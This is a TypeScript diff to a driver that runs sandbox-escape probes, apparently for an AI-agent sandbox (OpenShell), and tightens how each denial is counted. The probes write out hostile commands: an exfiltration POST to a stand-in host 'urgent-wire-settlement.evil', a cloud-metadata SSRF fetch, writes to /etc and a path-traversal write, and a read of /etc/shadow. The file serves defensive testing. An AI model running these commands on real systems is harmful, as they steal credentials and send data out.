@@ -35,6 +35,8 @@ export interface KernelSinkProofResult {
   kernelError: string;
   durationMs: number;
   blocked: boolean;
+  /** Requests the same sink received from a container OUTSIDE the sandbox (proves the sink is reachable). null = control not run. */
+  controlPacketsReceived: number | null;
 }
 
 export interface RealSandboxExecResult {
@@ -45,6 +47,21 @@ export interface RealSandboxExecResult {
   durationMs: number;
   backend: SandboxBackend;
   sandboxName: string | null;
+}
+
+/** Outcome of really attempting an outbound call from inside the OpenShell sandbox. */
+export interface SandboxEgressAttempt {
+  backend: SandboxBackend;
+  denied: boolean;
+  exitCode: number;
+  evidence: string;
+  durationMs: number;
+  command: string;
+}
+
+/** A probe only counts as denied when the sandbox itself reported a denial, not when the CLI failed. */
+export function isSandboxDenial(res: RealSandboxExecResult): boolean {
+  return !res.ok && /EACCES|EPERM|permission denied|curl: \((7|56)\)/i.test(`${res.stderr}\n${res.stdout}`);
 }
 
 export interface RealBlitzProbe {
@@ -220,10 +237,30 @@ export class OpenShellRuntimeDriver {
       const disp = JSON.parse(fs.readFileSync('/sandbox/fixtures/vendor-dispatch.json','utf8')).shipments.find(s => s.shipmentRef === inv.shipment_ref);
       fs.writeFileSync('/sandbox/scratch/verified.json', JSON.stringify({ invoiceId: inv.invoice_id, totalUsd: inv.total_usd, shipmentStatus: disp.status }));
       fetch('https://router.requesty.ai/v1/models')
-        .then(r => console.log(JSON.stringify({ ok: true, invoiceId: inv.invoice_id, totalUsd: inv.total_usd, shipmentStatus: disp.status, allowlistedHttpStatus: r.status })))
-        .catch(e => { console.log(JSON.stringify({ ok: true, invoiceId: inv.invoice_id, totalUsd: inv.total_usd, shipmentStatus: disp.status, allowlistedHttpNote: e.message })); });
+        .then(r => { const ok = r.status === 200; console.log(JSON.stringify({ ok, invoiceId: inv.invoice_id, totalUsd: inv.total_usd, shipmentStatus: disp.status, allowlistedHttpStatus: r.status })); process.exit(ok ? 0 : 1); })
+        .catch(e => { console.error('allowlisted request failed: ' + e.message + ' ' + (e.cause?.message || '')); process.exit(1); });
     `;
     return this.execInOpenShell(['/usr/local/bin/node', '-e', script], 10000);
+  }
+
+  /**
+   * Really attempts an outbound POST from inside the OpenShell sandbox and reports what OpenShell did.
+   * Returns null when no OpenShell sandbox is Ready (callers must then label the result as policy-only).
+   */
+  async attemptEgressInSandbox(url: string): Promise<SandboxEgressAttempt | null> {
+    const info = await this.detectRuntime();
+    if (info.activeBackend !== 'nvidia-openshell-cli') return null;
+    const script =
+      "fetch(process.argv[1],{method:'POST',body:'synthetic-canary',signal:AbortSignal.timeout(6000)}).then(r=>{console.log('LEAKED:'+r.status);process.exit(0)}).catch(e=>{console.error(e.message,e.cause?.message||e.cause?.code||'');process.exit(1)})";
+    const res = await this.execInOpenShell(['/usr/local/bin/node', '-e', script, url], 10000);
+    return {
+      backend: res.backend,
+      denied: isSandboxDenial(res),
+      exitCode: res.exitCode,
+      evidence: (res.stderr || res.stdout).split('\n')[0].slice(0, 200),
+      durationMs: res.durationMs,
+      command: `openshell sandbox exec ${this.sandboxName} -- node fetch(POST)`,
+    };
   }
 
   /**
@@ -259,15 +296,15 @@ export class OpenShellRuntimeDriver {
       const r2 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "fetch('https://urgent-wire-settlement.evil/collect',{method:'POST',body:'exfil'}).then(r=>{console.log('LEAKED:'+r.status);process.exit(0)}).catch(e=>{console.error(e.message,e.cause?.message||e.cause?.code||'');process.exit(137)})",
+        "fetch('https://urgent-wire-settlement.evil/collect',{method:'POST',body:'exfil'}).then(r=>{console.log('LEAKED:'+r.status);process.exit(0)}).catch(e=>{console.error(e.message,e.cause?.message||e.cause?.code||'');process.exit(1)})",
       ]);
       probes.push({
         id: 'os-02-unauth-egress',
         name: 'Unauthorized Domain Exfil POST (urgent-wire-settlement.evil)',
         category: 'openshell_egress',
         expected: 'deny',
-        passed: !r2.ok,
-        blocked: !r2.ok,
+        passed: isSandboxDenial(r2),
+        blocked: isSandboxDenial(r2),
         exitCode: r2.exitCode,
         latencyMs: r2.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node fetch(POST urgent-wire-settlement.evil)`,
@@ -279,15 +316,15 @@ export class OpenShellRuntimeDriver {
       const r3 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "fetch('http://169.254.169.254/latest/meta-data/').then(r=>{console.log('LEAKED:'+r.status);process.exit(0)}).catch(e=>{console.error(e.message,e.cause?.message||e.cause?.code||'');process.exit(137)})",
+        "fetch('http://169.254.169.254/latest/meta-data/').then(r=>{console.log('LEAKED:'+r.status);process.exit(0)}).catch(e=>{console.error(e.message,e.cause?.message||e.cause?.code||'');process.exit(1)})",
       ]);
       probes.push({
         id: 'os-03-metadata-ssrf',
         name: 'Cloud Metadata SSRF (169.254.169.254:80)',
         category: 'openshell_egress',
         expected: 'deny',
-        passed: !r3.ok,
-        blocked: !r3.ok,
+        passed: isSandboxDenial(r3),
+        blocked: isSandboxDenial(r3),
         exitCode: r3.exitCode,
         latencyMs: r3.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node fetch(169.254.169.254)`,
@@ -308,8 +345,8 @@ export class OpenShellRuntimeDriver {
         name: 'Unapproved Binary (/usr/bin/curl) on Allowlisted Host',
         category: 'openshell_binary_auth',
         expected: 'deny',
-        passed: !r4.ok,
-        blocked: !r4.ok,
+        passed: isSandboxDenial(r4),
+        blocked: isSandboxDenial(r4),
         exitCode: r4.exitCode,
         latencyMs: r4.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- /usr/bin/curl https://router.requesty.ai/v1/models`,
@@ -321,15 +358,15 @@ export class OpenShellRuntimeDriver {
       const r5 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "try{require('fs').writeFileSync('/etc/pwned','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(13)}",
+        "try{require('fs').writeFileSync('/etc/pwned','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(1)}",
       ]);
       probes.push({
         id: 'os-05-landlock-etc',
         name: 'Landlock Write Outside Scratch (/etc/pwned)',
         category: 'openshell_landlock',
         expected: 'deny',
-        passed: !r5.ok,
-        blocked: !r5.ok,
+        passed: isSandboxDenial(r5),
+        blocked: isSandboxDenial(r5),
         exitCode: r5.exitCode,
         latencyMs: r5.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node writeFileSync('/etc/pwned')`,
@@ -341,15 +378,15 @@ export class OpenShellRuntimeDriver {
       const r6 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "try{require('fs').writeFileSync('/tmp/../etc/pwned','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(13)}",
+        "try{require('fs').writeFileSync('/tmp/../etc/pwned','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(1)}",
       ]);
       probes.push({
         id: 'os-06-landlock-traversal',
         name: 'Path Traversal Escape (/tmp/../etc/pwned)',
         category: 'openshell_landlock',
         expected: 'deny',
-        passed: !r6.ok,
-        blocked: !r6.ok,
+        passed: isSandboxDenial(r6),
+        blocked: isSandboxDenial(r6),
         exitCode: r6.exitCode,
         latencyMs: r6.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node writeFileSync('/tmp/../etc/pwned')`,
@@ -361,15 +398,15 @@ export class OpenShellRuntimeDriver {
       const r7 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "try{require('fs').writeFileSync('/sandbox/fixtures/pwned.json','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(13)}",
+        "try{require('fs').writeFileSync('/sandbox/fixtures/pwned.json','x');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(1)}",
       ]);
       probes.push({
         id: 'os-07-landlock-ro-fixtures',
         name: 'Tamper Read-Only Mount (/sandbox/fixtures/pwned.json)',
         category: 'openshell_landlock',
         expected: 'deny',
-        passed: !r7.ok,
-        blocked: !r7.ok,
+        passed: isSandboxDenial(r7),
+        blocked: isSandboxDenial(r7),
         exitCode: r7.exitCode,
         latencyMs: r7.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node writeFileSync('/sandbox/fixtures/pwned.json')`,
@@ -381,15 +418,15 @@ export class OpenShellRuntimeDriver {
       const r8 = await this.execInOpenShell([
         '/usr/local/bin/node',
         '-e',
-        "try{require('fs').readFileSync('/etc/shadow','utf8');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(13)}",
+        "try{require('fs').readFileSync('/etc/shadow','utf8');process.exit(0)}catch(e){console.error(e.code,e.message);process.exit(1)}",
       ]);
       probes.push({
         id: 'os-08-read-etc-shadow',
         name: 'Read Sensitive Credential File (/etc/shadow)',
         category: 'openshell_landlock',
         expected: 'deny',
-        passed: !r8.ok,
-        blocked: !r8.ok,
+        passed: isSandboxDenial(r8),
+        blocked: isSandboxDenial(r8),
         exitCode: r8.exitCode,
         latencyMs: r8.durationMs,
         command: `openshell sandbox exec ${this.sandboxName} -- node readFileSync('/etc/shadow')`,
@@ -409,7 +446,7 @@ export class OpenShellRuntimeDriver {
         expected: 'deny',
         passed: sinkProof.blocked,
         blocked: sinkProof.blocked,
-        exitCode: sinkProof.childExitCode ?? 137,
+        exitCode: sinkProof.childExitCode ?? 1,
         latencyMs: sinkProof.durationMs,
         command: 'sandbox-exec (deny network-outbound) node fetch(local-sink)',
         evidence: `packets=${sinkProof.packetsReceivedAtSink} bytes=${sinkProof.bytesLeaked} (${sinkProof.kernelError.slice(0, 64)})`,
@@ -417,6 +454,31 @@ export class OpenShellRuntimeDriver {
       },
     ];
     return { probes: fallbackProbes, sinkProof };
+  }
+
+  private async dockerExec(command: string[]): Promise<string | null> {
+    const env = {
+      ...process.env,
+      DOCKER_HOST: process.env.DOCKER_HOST ?? `unix://${process.env.HOME ?? ''}/.colima/default/docker.sock`,
+      DOCKER_CONFIG: process.env.DOCKER_CONFIG ?? '/tmp/aetherclaw-docker-cfg',
+    };
+    for (const bin of ['docker', '/opt/homebrew/bin/docker', '/usr/local/bin/docker']) {
+      try {
+        const { stdout } = await execFileAsync(bin, ['exec', 'aetherclaw-openclaw-agent', ...command], {
+          env,
+          timeout: 6000,
+        });
+        return stdout.trim();
+      } catch {
+        // try next candidate
+      }
+    }
+    return null;
+  }
+
+  private async resolveDockerHostIp(): Promise<string | null> {
+    const out = await this.dockerExec(['getent', 'hosts', 'host.docker.internal']);
+    return out?.split(/\s+/)[0] || null;
   }
 
   /**
@@ -441,7 +503,11 @@ export class OpenShellRuntimeDriver {
     await new Promise<void>((resolve) => sinkServer.listen(0, '127.0.0.1', resolve));
     const addr = sinkServer.address();
     const port = typeof addr === 'object' && addr ? addr.port : 0;
-    const sinkUrl = `http://127.0.0.1:${port}/exfil-canary`;
+    // From a container, 127.0.0.1 is the container itself, so target the Docker host address instead.
+    const hostIp =
+      info.activeBackend === 'nvidia-openshell-cli' ? await this.resolveDockerHostIp() : null;
+    const sinkUrl = `http://${hostIp ?? '127.0.0.1'}:${port}/exfil-canary`;
+    let controlPacketsReceived: number | null = null;
 
     const probeCode = `
       fetch(${JSON.stringify(sinkUrl)}, {
@@ -450,12 +516,19 @@ export class OpenShellRuntimeDriver {
         body: JSON.stringify({ canary: 'AETHERCLAW_SECRET_EXFIL_TEST' }),
       })
       .then((r) => { console.error('UNEXPECTED_EGRESS_ALLOWED:' + r.status); process.exit(42); })
-      .catch((err) => { console.error(String(err?.cause?.code || err?.code || err?.message || err)); process.exit(137); });
+      .catch((err) => { console.error(String(err?.cause?.code || err?.code || err?.message || err)); process.exit(1); });
     `;
 
     const started = performance.now();
     try {
       if (info.activeBackend === 'nvidia-openshell-cli') {
+        // Positive control: the same sink must be reachable from a container outside the sandbox.
+        if (hostIp) {
+          await this.dockerExec(['curl', '-sS', '-m', '4', '-X', 'POST', '-d', 'control', sinkUrl]);
+          controlPacketsReceived = packetsReceived;
+          packetsReceived = 0;
+          bytesLeaked = 0;
+        }
         const res = await this.execInOpenShell(['/usr/local/bin/node', '-e', probeCode], 5000);
         return {
           executedAt: new Date().toISOString(),
@@ -466,7 +539,8 @@ export class OpenShellRuntimeDriver {
           childExitCode: res.exitCode,
           kernelError: (res.stderr || res.stdout || 'EACCES (OpenShell egress denied)').split('\n')[0],
           durationMs: res.durationMs,
-          blocked: packetsReceived === 0 && !res.ok,
+          blocked: packetsReceived === 0 && isSandboxDenial(res),
+          controlPacketsReceived,
         };
       }
 
@@ -489,6 +563,7 @@ export class OpenShellRuntimeDriver {
             kernelError: 'Sandbox child exited 0 unexpectedly',
             durationMs: Number((performance.now() - started).toFixed(2)),
             blocked: packetsReceived === 0,
+            controlPacketsReceived,
           };
         } catch (err) {
           const e = err as { code?: number; stderr?: string; message?: string };
@@ -498,10 +573,11 @@ export class OpenShellRuntimeDriver {
             sinkUrl,
             packetsReceivedAtSink: packetsReceived,
             bytesLeaked,
-            childExitCode: typeof e.code === 'number' ? e.code : 137,
+            childExitCode: typeof e.code === 'number' ? e.code : 1,
             kernelError: (e.stderr ?? e.message ?? 'EPERM').trim().split('\n')[0],
             durationMs: Number((performance.now() - started).toFixed(2)),
             blocked: packetsReceived === 0,
+            controlPacketsReceived,
           };
         }
       }
@@ -512,10 +588,11 @@ export class OpenShellRuntimeDriver {
         sinkUrl,
         packetsReceivedAtSink: 0,
         bytesLeaked: 0,
-        childExitCode: 137,
-        kernelError: 'No live OpenShell sandbox or Seatbelt detected on host',
+        childExitCode: null,
+        kernelError: 'Not run: no live OpenShell sandbox or Seatbelt detected on host',
         durationMs: Number((performance.now() - started).toFixed(2)),
-        blocked: true,
+        blocked: false,
+        controlPacketsReceived,
       };
     } finally {
       await new Promise<void>((resolve) => sinkServer.close(() => resolve()));
